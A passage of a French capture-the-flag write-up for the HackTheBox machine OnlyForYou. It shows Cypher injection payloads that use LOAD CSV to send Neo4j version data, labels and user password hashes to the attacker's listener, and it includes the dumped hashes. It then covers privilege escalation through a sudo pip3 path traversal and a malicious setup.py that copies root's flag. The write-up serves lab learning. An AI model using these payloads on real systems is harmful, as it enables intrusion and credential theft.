+</span></span><span class="line"><span class="cl"><span class="s1">| employee |</span>
+</span></span><span class="line"><span class="cl"><span class="s1">+----------+</span>
+</span></span></code></pre></div><p>On continue en listant les propriétés des dits &ldquo;labels&rdquo;, donc <code>password</code> et <code>username</code></p>
+<div class="highlight"><pre tabindex="0" class="chroma"><code class="language-shell" data-lang="shell"><span class="line"><span class="cl"><span class="gp">$ </span><span class="nf">python3</span> cyphermap.py <span class="l">-u</span> <span class="s2">&#34;http://127.0.0.1:8001/search&#34;</span> <span class="l">-d</span> <span class="s2">&#34;search=Sa*&#34;</span> <span class="l">-c</span> <span class="s2">&#34;session=540057a5-b367-4a0c-997e-cc29acd7561f;&#34;</span>  <span class="l">-s</span> Sarah <span class="l">-P</span> user
+</span></span><span class="line"><span class="cl">
+</span></span><span class="line"><span class="cl"><span class="nf">Cypher</span> Mapping Tool by sectroyer v0.4
+</span></span><span class="line"><span class="cl">
+</span></span><span class="line"><span class="cl"><span class="nf">Injection</span> type: <span class="s1">&#39;</span>
+</span></span><span class="line"><span class="cl"><span class="s1">Dumping properties for label: user...</span>
+</span></span><span class="line"><span class="cl"><span class="s1">Number of label &#39;</span>user<span class="s1">&#39; properties: 2</span>
+</span></span><span class="line"><span class="cl"><span class="s1">Size of property number 1/2: 8</span>
+</span></span><span class="line"><span class="cl"><span class="s1">Value of property number 1/2: password</span>
+</span></span><span class="line"><span class="cl"><span class="s1">Size of property number 2/2: 8</span>
+</span></span><span class="line"><span class="cl"><span class="s1">Value of property number 2/2: username</span>
+</span></span><span class="line"><span class="cl">
+</span></span><span class="line"><span class="cl"><span class="s1">Label: user</span>
+</span></span><span class="line"><span class="cl">
+</span></span><span class="line"><span class="cl"><span class="s1">Properties:</span>
+</span></span><span class="line"><span class="cl"><span class="s1">+----------+</span>
+</span></span><span class="line"><span class="cl"><span class="s1">| user     |</span>
+</span></span><span class="line"><span class="cl"><span class="s1">+----------+</span>
+</span></span><span class="line"><span class="cl"><span class="s1">| password |</span>
+</span></span><span class="line"><span class="cl"><span class="s1">| username |</span>
+</span></span><span class="line"><span class="cl"><span class="s1">+----------+</span>
+</span></span></code></pre></div><p>Enfin, on récupère les  <code>keys</code> des <code>properties</code> appartenants aux label <code>user</code>  . C&rsquo;est lent mais au bout de quelques minutes&hellip;on obtient les hash des password.</p>
+<div class="highlight"><pre tabindex="0" class="chroma"><code class="language-shell" data-lang="shell"><span class="line"><span class="cl"><span class="gp">$ </span><span class="nf">python3</span> cyphermap.py <span class="l">-u</span> <span class="s2">&#34;http://127.0.0.1:8001/search&#34;</span> <span class="l">-d</span> <span class="s2">&#34;search=Sa*&#34;</span> <span class="l">-c</span> <span class="s2">&#34;session=540057a5-b367-4a0c-997e-cc29acd7561f;&#34;</span>  <span class="l">-s</span> Sarah <span class="l">-P</span> user <span class="l">-K</span> username,password
+</span></span><span class="line"><span class="cl">
+</span></span><span class="line"><span class="cl"><span class="nf">Cypher</span> Mapping Tool by sectroyer v0.4
+</span></span><span class="line"><span class="cl"><span class="nf">Injection</span> type: <span class="s1">&#39;</span>
+</span></span><span class="line"><span class="cl"><span class="s1">Dumping keys for property: username,password and label: user</span>
+</span></span><span class="line"><span class="cl"><span class="s1">Number of label &#39;</span>user<span class="s1">&#39; and property &#39;</span>username<span class="s1">&#39; keys: 2</span>
+</span></span><span class="line"><span class="cl"><span class="s1">Size of key number 1/2 of property &#39;</span>username<span class="s1">&#39;: 5</span>
+</span></span><span class="line"><span class="cl"><span class="s1">Value of key number 1/2: admin</span>
+</span></span><span class="line"><span class="cl"><span class="s1">Size of key number 2/2 of property &#39;</span>username<span class="s1">&#39;: 4</span>
+</span></span><span class="line"><span class="cl"><span class="s1">Value of key number 2/2: john</span>
+</span></span><span class="line"><span class="cl"><span class="s1">Number of label &#39;</span>user<span class="s1">&#39; and property &#39;</span>password<span class="s1">&#39; keys: 2</span>
+</span></span><span class="line"><span class="cl"><span class="s1">Size of key number 1/2 of property &#39;</span>password<span class="s1">&#39;: 64</span>
+</span></span><span class="line"><span class="cl"><span class="s1">Value of key number 1/2: 8c6976e5b5410415bde908bd4dee15dfb167a9c873fc4bb8a81f6f2ab448a918</span>
+</span></span><span class="line"><span class="cl"><span class="s1">Size of key number 2/2 of property &#39;</span>password<span class="s1">&#39;: 64</span>
+</span></span><span class="line"><span class="cl"><span class="s1">Value of key number 2/2: a85e870c05825afeac63215d5e845aa7f3088cd15359ea88fa4061c6411c55f6</span>
+</span></span><span class="line"><span class="cl">
+</span></span><span class="line"><span class="cl"><span class="s1">Label: user</span>
+</span></span><span class="line"><span class="cl"><span class="s1">Property: username,password</span>
+</span></span><span class="line"><span class="cl"><span class="s1">Keys:</span>
+</span></span><span class="line"><span class="cl"><span class="s1">+----------+------------------------------------------------------------------+</span>
+</span></span><span class="line"><span class="cl"><span class="s1">| username | password                                                         |</span>
+</span></span><span class="line"><span class="cl"><span class="s1">+----------+------------------------------------------------------------------+</span>
+</span></span><span class="line"><span class="cl"><span class="s1">| admin    | 8c6976e5b5410415bde908bd4dee15dfb167a9c873fc4bb8a81f6f2ab448a918 |</span>
+</span></span><span class="line"><span class="cl"><span class="s1">| john     | a85e870c05825afeac63215d5e845aa7f3088cd15359ea88fa4061c6411c55f6 |</span>
+</span></span><span class="line"><span class="cl"><span class="s1">+----------+------------------------------------------------------------------+</span>
+</span></span></code></pre></div><p>On connaissait déjà le mot de passe d&rsquo; <code>admin</code>  car on est connecté avec, crackstation a les deux mais surtout celui de <code>john</code> :</p>
+<figure class="photo" id="fig-19">
+<a class="zoom-in" href="#zoom-19" aria-label="Agrandir l’image"><img src="/img/HTB-OnlyForYou-15_hu_53c64c7dd196f84d.webp" alt="" width="898" height="117" loading="lazy" decoding="async"></a>
+</figure>
+<div class="zoom photo" id="zoom-19" role="dialog" aria-label="">
+<a class="zoom-close" href="#fig-19"><span>[fermer]</span></a>
+<img src="/img/HTB-OnlyForYou-15.png" alt="" loading="lazy" decoding="async">
+<a class="zoom-orig" href="/img/HTB-OnlyForYou-15.png">Ouvrir le fichier original</a>
+</div><h4 id="hacktricks">HackTricks<a class="pil" href="#hacktricks" aria-label="Lien vers cette section">§</a></h4><p>Autre méthode cette fois avec un serveur en local qui catch les requêtes avec les infos dedans.</p>
+<p>Check avec la version neo4j du serveur</p>
+<div class="highlight"><pre tabindex="0" class="chroma"><code class="language-shell" data-lang="shell"><span class="line"><span class="cl"><span class="s1">&#39; OR 1=1 WITH 1 as a  CALL dbms.components() YIELD name, versions, edition UNWIND versions as version LOAD CSV FROM &#39;</span>http://10.10.16.69:8443/?version=<span class="s1">&#39; + version + &#39;</span><span class="o">&amp;</span><span class="nv">name</span>=<span class="s1">&#39; + name + &#39;</span><span class="o">&amp;</span><span class="nv">edition</span>=<span class="s1">&#39; + edition as l RETURN 0 as _0 // </span>
+</span></span></code></pre></div><p>Curl commande</p>
+<div class="highlight"><pre tabindex="0" class="chroma"><code class="language-shell" data-lang="shell"><span class="line"><span class="cl"><span class="gp">$ </span><span class="nf">curl</span> <span class="l">-ski</span> <span class="l">-X</span> $<span class="s1">&#39;POST&#39;</span> \
+</span></span><span class="line"><span class="cl"><span class="l">-H</span> $<span class="s1">&#39;Host: 127.0.0.1:8001&#39;</span> \
+</span></span><span class="line"><span class="cl"><span class="l">-b</span> $<span class="s1">&#39;session=540057a5-b367-4a0c-997e-cc29acd7561f&#39;</span> \
+</span></span><span class="line"><span class="cl"><span class="l">--data-binary</span> $<span class="s1">&#39;search=%27+OR+1%3D1+WITH+1+as+a++CALL+dbms.components%28%29+YIELD+name%2C+versions%2C+edition+UNWIND+versions+as+version+LOAD+CSV+FROM+%27http%3A%2F%2F10.10.16.69%3A8443%2F%3Fversion%3D%27+%2B+version+%2B+%27%26name%3D%27+%2B+name+%2B+%27%26edition%3D%27+%2B+edition+as+l+RETURN+0+as+_0+%2F%2F&#39;</span>$ \
+</span></span><span class="line"><span class="cl"><span class="s1">&#39;http://127.0.0.1:8001/search&#39;</span>
+</span></span></code></pre></div><p>ça marche et dans la requête on obtient les informations (version neo4j)</p>
+<div class="highlight"><pre tabindex="0" class="chroma"><code class="language-shell" data-lang="shell"><span class="line"><span class="cl"><span class="gp">$ </span><span class="nf">python3</span> <span class="l">-m</span> http.server 8443
+</span></span><span class="line"><span class="cl"><span class="nf">Serving</span> HTTP on 0.0.0.0 port 8443 <span class="o">(</span><span class="nf">http://0.0.0.0:8443/</span><span class="o">)</span> ...
+</span></span><span class="line"><span class="cl"><span class="nf">10.10.11.210</span> - - [13/Aug/2023 11:32:16] code 400, message Bad request syntax <span class="o">(</span><span class="s1">&#39;GET /?version=5.6.0&amp;name=Neo4j Kernel&amp;edition=community HTTP/1.1&#39;</span><span class="o">)</span>
+</span></span><span class="line"><span class="cl"><span class="nf">10.10.11.210</span> - - [13/Aug/2023 11:32:16] <span class="s2">&#34;GET /?version=5.6.0&amp;name=Neo4j Kernel&amp;edition=community HTTP/1.1&#34;</span> 400 -
+</span></span></code></pre></div><p>Plus on voit qu&rsquo;on peut extraire les hash des mots de passe !</p>
+<div class="highlight"><pre tabindex="0" class="chroma"><code class="language-bash" data-lang="bash"><span class="line"><span class="cl"><span class="s1">&#39; OR 1=1 WITH 1 as a  call apoc.systemdb.graph() yield nodes LOAD CSV FROM &#39;</span>http://10.10.16.69:8443/?nodes=<span class="s1">&#39; + apoc.convert.toJson(nodes) as l RETURN 1 //  </span>
+</span></span></code></pre></div><p>marche pas APOC n&rsquo;a pas l&rsquo;air dispo, les logs debug ne monternt pas le module d&rsquo;ailleurs&hellip;.</p>
+<p>On liste les tables (labels)</p>
+<div class="highlight"><pre tabindex="0" class="chroma"><code class="language-bash" data-lang="bash"><span class="line"><span class="cl"><span class="s1">&#39; OR 1=1 WITH 1 as a  CALL db.labels() yield label LOAD CSV FROM &#39;</span>http://10.10.16.69:8443/?l=<span class="s1">&#39;+label as l RETURN 0 as _0 //</span>
+</span></span></code></pre></div><p>Resultat : <code>user</code> et <code>employee</code></p>
+<div class="highlight"><pre tabindex="0" class="chroma"><code class="language-shell" data-lang="shell"><span class="line"><span class="cl"><span class="gp">$ </span><span class="nf">python3</span> <span class="l">-m</span> http.server 8443
+</span></span><span class="line"><span class="cl"><span class="nf">Serving</span> HTTP on 0.0.0.0 port 8443 <span class="o">(</span><span class="nf">http://0.0.0.0:8443/</span><span class="o">)</span> ...
+</span></span><span class="line"><span class="cl"><span class="nf">10.10.11.210</span> - - [13/Aug/2023 12:01:27] <span class="s2">&#34;GET /?l=user HTTP/1.1&#34;</span> 200 -
+</span></span><span class="line"><span class="cl"><span class="nf">10.10.11.210</span> - - [13/Aug/2023 12:01:27] <span class="s2">&#34;GET /?l=employee HTTP/1.1&#34;</span> 200 -
+</span></span><span class="line"><span class="cl"><span class="nf">10.10.11.210</span> - - [13/Aug/2023 12:01:28] <span class="s2">&#34;GET /?l=user HTTP/1.1&#34;</span> 200 -
+</span></span><span class="line"><span class="cl"><span class="nf">10.10.11.210</span> - - [13/Aug/2023 12:01:28] <span class="s2">&#34;GET /?l=employee HTTP/1.1&#34;</span> 200 -
+</span></span><span class="line"><span class="cl"><span class="nf">10.10.11.210</span> - - [13/Aug/2023 12:01:28] <span class="s2">&#34;GET /?l=user HTTP/1.1&#34;</span> 200 -
+</span></span><span class="line"><span class="cl"><span class="nf">10.10.11.210</span> - - [13/Aug/2023 12:01:28] <span class="s2">&#34;GET /?l=employee HTTP/1.1&#34;</span> 200 -
+</span></span><span class="line"><span class="cl"><span class="nf">10.10.11.210</span> - - [13/Aug/2023 12:01:29] <span class="s2">&#34;GET /?l=user HTTP/1.1&#34;</span> 200 -
+</span></span><span class="line"><span class="cl"><span class="nf">10.10.11.210</span> - - [13/Aug/2023 12:01:29] <span class="s2">&#34;GET /?l=employee HTTP/1.1&#34;</span> 200 -
+</span></span><span class="line"><span class="cl"><span class="nf">10.10.11.210</span> - - [13/Aug/2023 12:01:29] <span class="s2">&#34;GET /?l=user HTTP/1.1&#34;</span> 200 -
+</span></span><span class="line"><span class="cl"><span class="nf">10.10.11.210</span> - - [13/Aug/2023 12:01:29] <span class="s2">&#34;GET /?l=employee HTTP/1.1&#34;</span> 200 -
+</span></span></code></pre></div><p>Donc on cherche à voir les propriété des utilisateurs, on adapte la requête donnée en <a href="https://book.hacktricks.xyz/pentesting-web/sql-injection/cypher-injection-neo4j#get-properties-of-a-key" target="_blank" rel="noopener">exemple</a> ( Flag -&gt; user)</p>
+<div class="highlight"><pre tabindex="0" class="chroma"><code class="language-bash" data-lang="bash"><span class="line"><span class="cl"><span class="s1">&#39; OR 1=1 WITH 1 as a MATCH (f:user) UNWIND keys(f) as p LOAD CSV FROM &#39;</span>http://10.10.16.69:8443/?<span class="s1">&#39; + p +&#39;</span>=<span class="s1">&#39;+toString(f[p]) as l RETURN 0 as _0 //</span>
+</span></span></code></pre></div><p>Resultat, on obtient les hash des mots de passe de <code>admin</code> et <code>john</code></p>
+<div class="highlight"><pre tabindex="0" class="chroma"><code class="language-shell" data-lang="shell"><span class="line"><span class="cl"><span class="gp">$ </span><span class="nf">python3</span> <span class="l">-m</span> http.server 8443
+</span></span><span class="line"><span class="cl"><span class="nf">Serving</span> HTTP on 0.0.0.0 port 8443 <span class="o">(</span><span class="nf">http://0.0.0.0:8443/</span><span class="o">)</span> ...
+</span></span><span class="line"><span class="cl"><span class="nf">10.10.11.210</span> - - [13/Aug/2023 11:50:47] <span class="s2">&#34;GET /?password=8c6976e5b5410415bde908bd4dee15dfb167a9c873fc4bb8a81f6f2ab448a918 HTTP/1.1&#34;</span> 200 -
+</span></span><span class="line"><span class="cl"><span class="nf">10.10.11.210</span> - - [13/Aug/2023 11:50:47] <span class="s2">&#34;GET /?username=admin HTTP/1.1&#34;</span> 200 -
+</span></span><span class="line"><span class="cl"><span class="nf">10.10.11.210</span> - - [13/Aug/2023 11:50:47] <span class="s2">&#34;GET /?password=a85e870c05825afeac63215d5e845aa7f3088cd15359ea88fa4061c6411c55f6 HTTP/1.1&#34;</span> 200 -
+</span></span><span class="line"><span class="cl"><span class="nf">10.10.11.210</span> - - [13/Aug/2023 11:50:47] <span class="s2">&#34;GET /?username=john HTTP/1.1&#34;</span> 200 -
+</span></span><span class="line"><span class="cl"><span class="nf">10.10.11.210</span> - - [13/Aug/2023 11:50:48] <span class="s2">&#34;GET /?password=8c6976e5b5410415bde908bd4dee15dfb167a9c873fc4bb8a81f6f2ab448a918 HTTP/1.1&#34;</span> 200 -
+</span></span><span class="line"><span class="cl"><span class="nf">10.10.11.210</span> - - [13/Aug/2023 11:50:48] <span class="s2">&#34;GET /?username=admin HTTP/1.1&#34;</span> 200 -
+</span></span><span class="line"><span class="cl"><span class="nf">10.10.11.210</span> - - [13/Aug/2023 11:50:48] <span class="s2">&#34;GET /?password=a85e870c05825afeac63215d5e845aa7f3088cd15359ea88fa4061c6411c55f6 HTTP/1.1&#34;</span> 200 -
+</span></span><span class="line"><span class="cl"><span class="nf">10.10.11.210</span> - - [13/Aug/2023 11:50:48] <span class="s2">&#34;GET /?username=john HTTP/1.1&#34;</span> 200 -
+</span></span><span class="line"><span class="cl"><span class="nf">10.10.11.210</span> - - [13/Aug/2023 11:50:49] <span class="s2">&#34;GET /?password=8c6976e5b5410415bde908bd4dee15dfb167a9c873fc4bb8a81f6f2ab448a918 HTTP/1.1&#34;</span> 200 -
+</span></span><span class="line"><span class="cl"><span class="nf">10.10.11.210</span> - - [13/Aug/2023 11:50:49] <span class="s2">&#34;GET /?username=admin HTTP/1.1&#34;</span> 200 -
+</span></span><span class="line"><span class="cl"><span class="nf">10.10.11.210</span> - - [13/Aug/2023 11:50:49] <span class="s2">&#34;GET /?password=a85e870c05825afeac63215d5e845aa7f3088cd15359ea88fa4061c6411c55f6 HTTP/1.1&#34;</span> 200 -
+</span></span><span class="line"><span class="cl"><span class="nf">10.10.11.210</span> - - [13/Aug/2023 11:50:49] <span class="s2">&#34;GET /?username=john HTTP/1.1&#34;</span> 200 -
+</span></span><span class="line"><span class="cl"><span class="nf">10.10.11.210</span> - - [13/Aug/2023 11:50:50] <span class="s2">&#34;GET /?password=8c6976e5b5410415bde908bd4dee15dfb167a9c873fc4bb8a81f6f2ab448a918 HTTP/1.1&#34;</span> 200 -
+</span></span><span class="line"><span class="cl"><span class="nf">10.10.11.210</span> - - [13/Aug/2023 11:50:50] <span class="s2">&#34;GET /?username=admin HTTP/1.1&#34;</span> 200 -
+</span></span><span class="line"><span class="cl"><span class="nf">10.10.11.210</span> - - [13/Aug/2023 11:50:50] <span class="s2">&#34;GET /?password=a85e870c05825afeac63215d5e845aa7f3088cd15359ea88fa4061c6411c55f6 HTTP/1.1&#34;</span> 200 -
+</span></span><span class="line"><span class="cl"><span class="nf">10.10.11.210</span> - - [13/Aug/2023 11:50:50] <span class="s2">&#34;GET /?username=john HTTP/1.1&#34;</span> 200 -
+</span></span><span class="line"><span class="cl"><span class="nf">10.10.11.210</span> - - [13/Aug/2023 11:50:51] <span class="s2">&#34;GET /?password=8c6976e5b5410415bde908bd4dee15dfb167a9c873fc4bb8a81f6f2ab448a918 HTTP/1.1&#34;</span> 200 -
+</span></span><span class="line"><span class="cl"><span class="nf">10.10.11.210</span> - - [13/Aug/2023 11:50:51] <span class="s2">&#34;GET /?username=admin HTTP/1.1&#34;</span> 200 -
+</span></span><span class="line"><span class="cl"><span class="nf">10.10.11.210</span> - - [13/Aug/2023 11:50:51] <span class="s2">&#34;GET /?password=a85e870c05825afeac63215d5e845aa7f3088cd15359ea88fa4061c6411c55f6 HTTP/1.1&#34;</span> 200 -
+</span></span><span class="line"><span class="cl"><span class="nf">10.10.11.210</span> - - [13/Aug/2023 11:50:51] <span class="s2">&#34;GET /?username=john HTTP/1.1&#34;</span> 200 -
+</span></span></code></pre></div><h2 id="ssh-avec-john">SSH avec John<a class="pil" href="#ssh-avec-john" aria-label="Lien vers cette section">§</a></h2><p>ssh avec john et le flag user est là</p>
+<div class="highlight"><pre tabindex="0" class="chroma"><code class="language-shell" data-lang="shell"><span class="line"><span class="cl"><span class="gp">$ </span><span class="nf">ssh</span> john@only4you.htb
+</span></span><span class="line"><span class="cl"><span class="nf">Are</span> you sure you want to continue connecting <span class="o">(</span><span class="nf">yes/no/[fingerprint]</span><span class="o">)</span>? yes
+</span></span><span class="line"><span class="cl"><span class="nf">Warning:</span> Permanently added <span class="s1">&#39;only4you.htb,10.10.11.210&#39;</span> <span class="o">(</span><span class="nf">ECDSA</span><span class="o">)</span> to the list of known hosts.
+</span></span><span class="line"><span class="cl"><span class="nf">john@only4you.htb</span><span class="s1">&#39;s password:</span>
+</span></span><span class="line"><span class="cl"><span class="s1">Welcome to Ubuntu 20.04.6 LTS (GNU/Linux 5.4.0-146-generic x86_64)</span>
+</span></span><span class="line"><span class="cl"><span class="s1">...</span>
+</span></span><span class="line"><span class="cl"><span class="s1">Last login: Sun Aug 13 05:38:31 2023 from 10.10.14.198</span>
+</span></span><span class="line"><span class="cl">
+</span></span><span class="line"><span class="cl"><span class="s1">[john@only4you:~]$ cat user.txt</span>
+</span></span><span class="line"><span class="cl"><span class="s1">47967b***********************</span>
+</span></span></code></pre></div><h2 id="pip-to-root">PIP to root<a class="pil" href="#pip-to-root" aria-label="Lien vers cette section">§</a></h2><p>Reconaissance dans l&rsquo;environnement de <code>john</code> via <code>sudo</code>.</p>
+<div class="highlight"><pre tabindex="0" class="chroma"><code class="language-shell" data-lang="shell"><span class="line"><span class="cl"><span class="nf">[john@only4you:~]</span>$ sudo <span class="l">-l</span>
+</span></span><span class="line"><span class="cl"><span class="nf">Matching</span> Defaults entries for john on only4you:
+</span></span><span class="line"><span class="cl">    <span class="nf">env_reset,</span> mail_badpass, secure_path=/usr/local/sbin\:/usr/local/bin\:/usr/sbin\:/usr/bin\:/sbin\:/bin\:/snap/bin
+</span></span><span class="line"><span class="cl">
+</span></span><span class="line"><span class="cl"><span class="nf">User</span> john may run the following commands on only4you:
+</span></span><span class="line"><span class="cl">    <span class="o">(</span><span class="nf">root</span><span class="o">)</span> NOPASSWD: /usr/bin/pip3 download http\://127.0.0.1\:3000/*.tar.gz
+</span></span></code></pre></div><p>C&rsquo;est sûrement là que ça va se passer, via <code>pip3</code> en tant que <code>root</code>
+gtfobin pour PIP, doc de PIP &hellip;.</p>
+<p>Je maintiens le pivot via Chisel et me penche sur ce qui n&rsquo;a pas encore servi, Gogs</p>
+<h3 id="gogs-sur-1270013000">Gogs sur 127.0.0.1:3000<a class="pil" href="#gogs-sur-1270013000" aria-label="Lien vers cette section">§</a></h3><figure class="photo" id="fig-20">
+<a class="zoom-in" href="#zoom-20" aria-label="Agrandir l’image"><img src="/img/HTB-OnlyForYou-17_hu_8aa4f537b4249651.webp" alt="" width="941" height="654" loading="lazy" decoding="async"></a>
+</figure>
+<div class="zoom photo" id="zoom-20" role="dialog" aria-label="">
+<a class="zoom-close" href="#fig-20"><span>[fermer]</span></a>
+<img src="/img/HTB-OnlyForYou-17.png" alt="" loading="lazy" decoding="async">
+<a class="zoom-orig" href="/img/HTB-OnlyForYou-17.png">Ouvrir le fichier original</a>
+</div><p>Le service tourne et on a l&rsquo;emplacement des fichiers</p>
+<div class="highlight"><pre tabindex="0" class="chroma"><code class="language-bash" data-lang="bash"><span class="line"><span class="cl"><span class="nf">[john@only4you:~]</span>$ systemctl status gog*
+</span></span><span class="line"><span class="cl"><span class="nf">●</span> gogs.service - Gogs
+</span></span><span class="line"><span class="cl">     <span class="nf">Loaded:</span> loaded <span class="o">(</span><span class="nf">/etc/systemd/system/gogs.service</span><span class="o">;</span> <span class="nf">enabled</span><span class="o">;</span> <span class="nf">vendor</span> preset: enabled<span class="o">)</span>
+</span></span><span class="line"><span class="cl">     <span class="nf">Active:</span> active <span class="o">(</span><span class="nf">running</span><span class="o">)</span> since Sun 2023-08-13 10:26:09 UTC<span class="o">;</span> <span class="nf">4h</span> 33min ago
+</span></span><span class="line"><span class="cl">   <span class="nf">Main</span> PID: 1184
+</span></span><span class="line"><span class="cl">      <span class="nf">Tasks:</span> 6 <span class="o">(</span><span class="nf">limit:</span> 4573<span class="o">)</span>
+</span></span><span class="line"><span class="cl">     <span class="nf">Memory:</span> 68.4M
+</span></span><span class="line"><span class="cl">     <span class="nf">CGroup:</span> /system.slice/gogs.service
+</span></span><span class="line"><span class="cl">             <span class="nf">└─1184</span> /opt/gogs/gogs web
+</span></span></code></pre></div><p>Mais il n&rsquo;y a que <code>dev</code> qui ait les droits, <code>john</code> n&rsquo;étant pas non plus dans le groupe <code>dev</code></p>
+<div class="highlight"><pre tabindex="0" class="chroma"><code class="language-bash" data-lang="bash"><span class="line"><span class="cl"><span class="nf">[john@only4you:~]</span>$ ls <span class="l">-alF</span> /opt/
+</span></span><span class="line"><span class="cl"><span class="nf">total</span> 16
+</span></span><span class="line"><span class="cl"><span class="nf">drwxr-xr-x</span>  4 root root 4096 Dec  8  2022 ./
+</span></span><span class="line"><span class="cl"><span class="nf">drwxr-xr-x</span> 17 root root 4096 Mar 30 11:51 ../
+</span></span><span class="line"><span class="cl"><span class="nf">drwxr-----</span>  6 dev  dev  4096 Aug 13 15:00 gogs/
+</span></span><span class="line"><span class="cl"><span class="nf">drwxr-----</span>  6 dev  dev  4096 Mar 30 11:51 internal_app/
+</span></span><span class="line"><span class="cl"><span class="nf">[john@only4you:~]</span>$ id
+</span></span><span class="line"><span class="cl"><span class="nv">uid</span>=1000<span class="o">(</span><span class="nf">john</span><span class="o">)</span> gid=1000<span class="o">(</span><span class="nf">john</span><span class="o">)</span> groups=1000<span class="o">(</span><span class="nf">john</span><span class="o">)</span>
+</span></span></code></pre></div><h3 id="chemin-non-contraint">Chemin non contraint<a class="pil" href="#chemin-non-contraint" aria-label="Lien vers cette section">§</a></h3><p>je cherche où sont stockés les fichiers qu&rsquo;on peut dl mais je pense qu&rsquo;on peut directement exploiter le wildcard du genre <code>...:3000/*../../../../../home/john/x.tar.gz</code>
+Je teste pour voir,</p>
+<div class="highlight"><pre tabindex="0" class="chroma"><code class="language-bash" data-lang="bash"><span class="line"><span class="cl"><span class="nf">[john@only4you:~]</span>$ /usr/bin/pip3 download http://localhost:3000/../../../../../home/john/x.tar.gz
+</span></span><span class="line"><span class="cl"><span class="nf">Collecting</span> http://localhost:3000/../../../../../home/john/x.tar.gz
+</span></span><span class="line"><span class="cl">  <span class="nf">ERROR:</span> HTTP error 404 while getting http://localhost:3000/../../../../../home/john/x.tar.gz
+</span></span><span class="line"><span class="cl">  <span class="nf">ERROR:</span> Could not install requirement http://localhost:3000/../../../../../home/john/x.tar.gz because of error 404 Client Error: Not Found for url: http://localhost:3000/home/john/x.tar.gz
+</span></span><span class="line"><span class="cl"><span class="nf">ERROR:</span> Could not install requirement http://localhost:3000/../../../../../home/john/x.tar.gz because of HTTP error 404 Client Error: Not Found for url: http://localhost:3000/home/john/x.tar.gz for URL http://localhost:3000/../../../../../home/john/x.tar.gz
+</span></span></code></pre></div><p>Je ne sais pas si ça ne marche pas ou si c&rsquo;est parce que le fichier n&rsquo;existe pas, du coup je crée un fichier pour voir si l&rsquo;erreur est différente</p>
+<div class="highlight"><pre tabindex="0" class="chroma"><code class="language-bash" data-lang="bash"><span class="line"><span class="cl"><span class="nf">[john@only4you:~]</span>$ touch x.tar.gz
+</span></span><span class="line"><span class="cl">
+</span></span><span class="line"><span class="cl"><span class="nf">[john@only4you:~]</span>$ /usr/bin/pip3 download http://localhost:3000/../../../../../home/john/x.tar.gz
+</span></span><span class="line"><span class="cl"><span class="nf">Collecting</span> http://localhost:3000/../../../../../home/john/x.tar.gz
+</span></span><span class="line"><span class="cl">  <span class="nf">File</span> was already downloaded /home/john/x.tar.gz
+</span></span><span class="line"><span class="cl"><span class="nf">ERROR:</span> Exception:
+</span></span><span class="line"><span class="cl"><span class="nf">Traceback</span> <span class="o">(</span><span class="nf">most</span> recent call last<span class="o">)</span>:
+</span></span><span class="line"><span class="cl">  <span class="nf">File</span> <span class="s2">&#34;/usr/lib/python3.8/tarfile.py&#34;</span>, line 2318, in next
+</span></span><span class="line"><span class="cl">    <span class="nf">tarinfo</span> = self.tarinfo.fromtarfile<span class="o">(</span><span class="nf">self</span><span class="o">)</span>
+</span></span><span class="line"><span class="cl">  <span class="nf">File</span> <span class="s2">&#34;/usr/lib/python3.8/tarfile.py&#34;</span>, line 1105, in fromtarfile
+</span></span><span class="line"><span class="cl">    <span class="nf">obj</span> = cls.frombuf<span class="o">(</span><span class="nf">buf,</span> tarfile.encoding, tarfile.errors<span class="o">)</span>
+</span></span><span class="line"><span class="cl">  <span class="nf">File</span> <span class="s2">&#34;/usr/lib/python3.8/tarfile.py&#34;</span>, line 1041, in frombuf
+</span></span><span class="line"><span class="cl">    <span class="nf">raise</span> EmptyHeaderError<span class="o">(</span><span class="s2">&#34;empty header&#34;</span><span class="o">)</span>
+</span></span><span class="line"><span class="cl"><span class="nf">tarfile.EmptyHeaderError:</span> empty header
+</span></span><span class="line"><span class="cl">
+</span></span><span class="line"><span class="cl"><span class="nf">During</span> handling of the above exception, another exception occurred:
+</span></span><span class="line"><span class="cl"><span class="nf">...inutile...</span>
+</span></span><span class="line"><span class="cl">  <span class="nf">File</span> <span class="s2">&#34;/usr/lib/python3.8/tarfile.py&#34;</span>, line 2333, in next
+</span></span><span class="line"><span class="cl">    <span class="nf">raise</span> ReadError<span class="o">(</span><span class="s2">&#34;empty file&#34;</span><span class="o">)</span>
+</span></span><span class="line"><span class="cl"><span class="nf">tarfile.ReadError:</span> empty file
+</span></span></code></pre></div><p>C&rsquo;est ça, l&rsquo;erreur <code>ReadError(&quot;empty file&quot;)</code> confirme que ça marche.
+Test d&rsquo;un lien symbolique <code>x.tar.gz</code> vers <code>/root/root.txt</code> , nok.</p>
+<p>Recherche d&rsquo;infos pour crée une archive qui me donnerait un shell root ou une lecture du <code>/root/root.txt</code> &hellip;</p>
+<p>recherche sur  <code>pip tar gz malicious</code></p>
+<figure class="photo" id="fig-21">
+<a class="zoom-in" href="#zoom-21" aria-label="Agrandir l’image"><img src="/img/HTB-OnlyForYou-19_hu_6cc66dc4d8fc733e.webp" alt="" width="882" height="471" loading="lazy" decoding="async"></a>
+</figure>
+<div class="zoom photo" id="zoom-21" role="dialog" aria-label="">
+<a class="zoom-close" href="#fig-21"><span>[fermer]</span></a>
+<img src="/img/HTB-OnlyForYou-19.png" alt="" loading="lazy" decoding="async">
+<a class="zoom-orig" href="/img/HTB-OnlyForYou-19.png">Ouvrir le fichier original</a>
+</div><p>Je modifie juste le code  pour copier  le fichier dans le home de john plutôt que mettre un suid sur le bash.</p>
+<div class="highlight"><pre tabindex="0" class="chroma"><code class="language-python" data-lang="python"><span class="line"><span class="cl"><span class="kn">from</span> <span class="nn">setuptools</span> <span class="kn">import</span> <span class="n">setup</span><span class="p">,</span> <span class="n">find_packages</span>
+</span></span><span class="line"><span class="cl"><span class="kn">from</span> <span class="nn">setuptools.command.install</span> <span class="kn">import</span> <span class="n">install</span>
+</span></span><span class="line"><span class="cl"><span class="kn">from</span> <span class="nn">setuptools.command.egg_info</span> <span class="kn">import</span> <span class="n">egg_info</span>
+</span></span><span class="line"><span class="cl">
+</span></span><span class="line"><span class="cl"><span class="k">def</span> <span class="nf">RunCommand</span><span class="p">():</span>
+</span></span><span class="line"><span class="cl">        <span class="c1"># Arbitrary code here!</span>
+</span></span><span class="line"><span class="cl">        <span class="kn">import</span> <span class="nn">os</span><span class="p">;</span><span class="n">os</span><span class="o">.</span><span class="n">system</span><span class="p">(</span><span class="s2">&#34;cp /root/root.txt /home/john;chmod 777 /home/john/root.txt&#34;</span><span class="p">)</span>
+</span></span><span class="line"><span class="cl">
